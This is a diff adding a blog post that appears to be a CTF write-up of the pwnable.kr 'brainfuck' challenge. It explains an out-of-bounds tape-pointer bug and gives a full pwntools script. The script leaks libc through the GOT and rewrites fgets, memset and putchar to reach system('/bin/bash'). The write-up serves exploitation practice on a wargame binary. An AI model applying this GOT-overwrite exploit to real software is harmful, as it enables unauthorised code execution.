@@ -1,0 +1,90 @@
+---
+title: 'pwnable.kr - brainfuck'
+date: '2025-12-19'
+tags: ['pwn', 'binary exploitation', 'pwnable.kr', 'GOT', '32-bit', 'libc']
+draft: false
+images: []
+summary: 'the brainfuck interpreter lets the tape pointer wander out of bounds , so walk it into the GOT , leak libc one byte at a time , then rewrite fgets memset and putchar to land a shell'
+authors: ['default']
+---
+
+## Solution
+
+this is a fun one from pwnable.kr . the binary is a little brainfuck interpreter running over a global
+tape buffer , and the bug is that the pointer move commands are not bounds checked . so i can walk the
+tape pointer anywhere in memory i like , including backwards into the GOT , which happens to sit right
+before the tape . once the pointer is sitting on the GOT , the normal brainfuck commands become my
+read and write primitives :
+
+- the move commands slide the tape pointer around
+- the print command dumps the byte under the pointer , thats my leak
+- the input command reads a byte from me into the cell under the pointer , thats my write
+- plus and minus bump the current cell
+
+so effectively i have arbitrary read and write over the GOT just by writing brainfuck . lovely .
+
+### the plan
+
+1. walk the pointer from the tape back to the fgets GOT entry
+2. use the print command to dump the fgets entry byte by byte , thats my libc leak , subtract the
+   offset for the base
+3. use the input command to rewrite three GOT entries :
+   - fgets becomes system
+   - memset becomes gets
+   - putchar becomes main (so the program loops back around and asks me for input again)
+4. on the next round main calls what used to be memset (now gets) , i type /bin/bash , and the call
+   that used to be fgets is now system("/bin/bash")
+
+> why these three specifically ? because putchar casts its arg down to a single byte , so overwriting
+> it directly with a full address is a pain . so instead i chain it as fgets to system , memset to
+> gets , putchar to main and let the second run do the dirty work .
+
+### the exploit
+
+```python
+from pwn import *
+
+elf = ELF('./brainfuck_patched')
+io = process(elf.path)
+libc = ELF('./libc-2.23.so')
+
+add_ptr, sub_ptr = b'>', b'<'
+print_char, input_char = b'.', b','
+
+# walk from tape back to fgets@got
+payload  = sub_ptr * (elf.symbols['tape'] - elf.got['fgets'])
+
+# leak fgets@got one byte at a time
+payload += print_char + (print_char + add_ptr) * 3 + print_char
+payload += sub_ptr * 3                                   # back to start of fgets@got
+
+payload += (input_char + add_ptr) * 4                    # fgets  -> system
+payload += add_ptr * (elf.got['memset'] - elf.got['fgets'] - 0x4)
+payload += (input_char + add_ptr) * 4                    # memset -> gets
+payload += (input_char + add_ptr) * 4                    # putchar -> main
+payload += print_char
+
+io.sendlineafter(b'[ ]\n', payload)
+io.recv(1)
+
+fgets_leak = u32(io.recv(4))
+libc_base  = fgets_leak - libc.symbols['fgets']
+system_addr = libc_base + libc.symbols['system']
+gets_addr   = libc_base + libc.symbols['gets']
+
+io.send(p32(system_addr))         # fgets  -> system
+io.send(p32(gets_addr))           # memset -> gets
+io.send(p32(elf.symbols['main'])) # putchar -> main
+
+payload = b'/bin/bash\x00'
+io.sendlineafter(b'[ ]\n', payload)
+io.interactive()
+```
+
+so to recap , the out of bounds tape pointer gave me arbitrary read and write over the GOT , i leaked
+libc a byte at a time , redirected three functions , and on the loop back it turned into
+system("/bin/bash") . ggs .
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / pwnable.kr/brainfuck](https://github.com/HammadAhmedCheema/pwn/tree/main/pwnable.kr/brainfuck)
